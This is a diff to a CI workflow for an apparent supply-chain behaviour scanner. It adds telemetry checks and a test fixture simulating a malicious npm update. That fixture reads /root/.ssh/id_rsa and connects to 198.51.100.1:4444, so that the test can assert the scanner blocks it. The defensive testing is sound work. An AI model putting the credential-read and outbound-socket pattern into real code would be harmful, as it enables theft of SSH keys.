@@ -200,10 +200,14 @@ jobs:
             .telemetry.mode == "required" and
             .telemetry.status == "active" and
             (.telemetry.sensors | index("process.exec") != null) and
+            (.telemetry.sensors | index("network.connect") != null) and
+            (.telemetry.sensors | index("file.access") != null) and
             .baseline.stable == true and
             .candidate.stable == true and
             .baseline.installed_version == "1.0.0" and
             .candidate.installed_version == "1.1.0" and
+            (.baseline.summary.event_counts["network.connect"] // 0) > 0 and
+            (.candidate.summary.event_counts["network.connect"] // 0) > 0 and
             (.baseline.runs[0].events | length) > 0 and
             (.candidate.runs[0].events | length) > 0
           ' "$report"
@@ -236,10 +240,14 @@ jobs:
             .telemetry.mode == "required" and
             .telemetry.status == "active" and
             (.telemetry.sensors | index("process.exec") != null) and
+            (.telemetry.sensors | index("network.connect") != null) and
+            (.telemetry.sensors | index("file.access") != null) and
             .baseline.stable == true and
             .candidate.stable == true and
             .baseline.installed_version == "1.16.0" and
             .candidate.installed_version == "1.17.0" and
+            (.baseline.summary.event_counts["network.connect"] // 0) > 0 and
+            (.candidate.summary.event_counts["network.connect"] // 0) > 0 and
             (.baseline.runs[0].events | length) > 0 and
             (.candidate.runs[0].events | length) > 0
           ' "$report"
@@ -324,11 +332,102 @@ jobs:
           grep -Fq "block" out/e2e-npm-block/comment.md
           grep -Fq "hard-block-new-curl-fetch" out/e2e-npm-block/comment.md
 
+      - name: Prepare in-process exfiltration npm E2E fixture
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p "$RUNNER_TEMP/e2e-inproc/fixture"
+          cat > "$RUNNER_TEMP/e2e-inproc/fixture/package.json" <<'EOF'
+          {
+            "name": "limier-e2e-inproc",
+            "private": true,
+            "version": "0.0.0",
+            "dependencies": {
+              "left-pad": "1.0.0"
+            }
+          }
+          EOF
+          cat > "$RUNNER_TEMP/e2e-inproc/fixture/index.js" <<'EOF'
+          const fs = require("fs");
+          const net = require("net");
+          const leftPad = require("left-pad");
+
+          console.log(leftPad("limier", 8, "."));
+          if (process.env.LIMIER_VERSION_UNDER_TEST === "1.1.0") {
+            try {
+              fs.readFileSync("/root/.ssh/id_rsa", "utf8");
+            } catch (_) {}
+            const sock = net.createConnection({ host: "198.51.100.1", port: 4444 });
+            sock.setTimeout(250, () => sock.destroy());
+            sock.on("error", () => {});
+            sock.on("connect", () => sock.destroy());
+          }
+          EOF
+          cat > "$RUNNER_TEMP/e2e-inproc/scenario.yml" <<'EOF'
+          version: 1
+          name: e2e in-process exfil detection
+          repeats: 2
+          image: node:22
+          workdir: /workspace
+          network:
+            mode: default
+          telemetry:
+            mode: required
+          success:
+            exit_code: 0
+          steps:
+            - name: install dependency
+              run: install
+            - name: exercise package
+              run: exercise
+              command: node index.js
+          EOF
+
+      - name: E2E in-process credential read and socket connect blocks without shelling out
+        id: e2e-npm-inproc
+        continue-on-error: true
+        uses: ./
+        with:
+          dependency-files-changed: "true"
+          ecosystem: npm
+          package: left-pad
+          current: 1.0.0
+          candidate: 1.1.0
+          fixture: ${{ runner.temp }}/e2e-inproc/fixture
+          scenario: ${{ runner.temp }}/e2e-inproc/scenario.yml
+          upload-artifact: "false"
+          output-dir: out/e2e-npm-inproc
+
+      - name: Assert in-process exfiltration was blocked
+        shell: bash
+        run: |
+          set -euo pipefail
+          report=out/e2e-npm-inproc/report.json
+          test "${{ steps.e2e-npm-inproc.outcome }}" = "failure"
+          test "${{ steps.e2e-npm-inproc.outputs.status }}" = "ran"
+          test "${{ steps.e2e-npm-inproc.outputs.operator-recommendation }}" = "block"
+          test "${{ steps.e2e-npm-inproc.outputs.policy-exit-code }}" = "1"
+          test -O "$report"
+          jq -e '
+            .operator_recommendation == "block" and
+            .technical_verdict == "suspicious_diff" and
+            .telemetry.mode == "required" and
+            .telemetry.status == "active" and
+            (.telemetry.sensors | index("network.connect") != null) and
+            (.telemetry.sensors | index("file.access") != null) and
+            (any(.findings[]; .kind == "new_process_exec") | not) and
+            any(.findings[]; .kind == "new_sensitive_file_access" and .step == "exercise package" and (.message | contains("/root/.ssh/id_rsa"))) and
+            any(.findings[]; .kind == "new_network_connect" and .step == "exercise package" and (.message | contains("4444"))) and
+            any(.rule_hits[]; .category == "hard_block" and .rule_id == "hard-block-sensitive-credential-access")
+          ' "$report"
+          grep -Fq "block" out/e2e-npm-inproc/comment.md
+          grep -Fq "hard-block-sensitive-credential-access" out/e2e-npm-inproc/comment.md
+
       - name: Dump E2E diagnostics on failure
         if: failure()
         shell: bash
         run: |
-          for dir in out/e2e-npm-good out/e2e-pip-good out/e2e-npm-block; do
+          for dir in out/e2e-npm-good out/e2e-pip-good out/e2e-npm-block out/e2e-npm-inproc; do
             if [ -d "$dir" ]; then
               echo "=== $dir ==="
               for f in status.json summary.md build-summary.md report.json; do
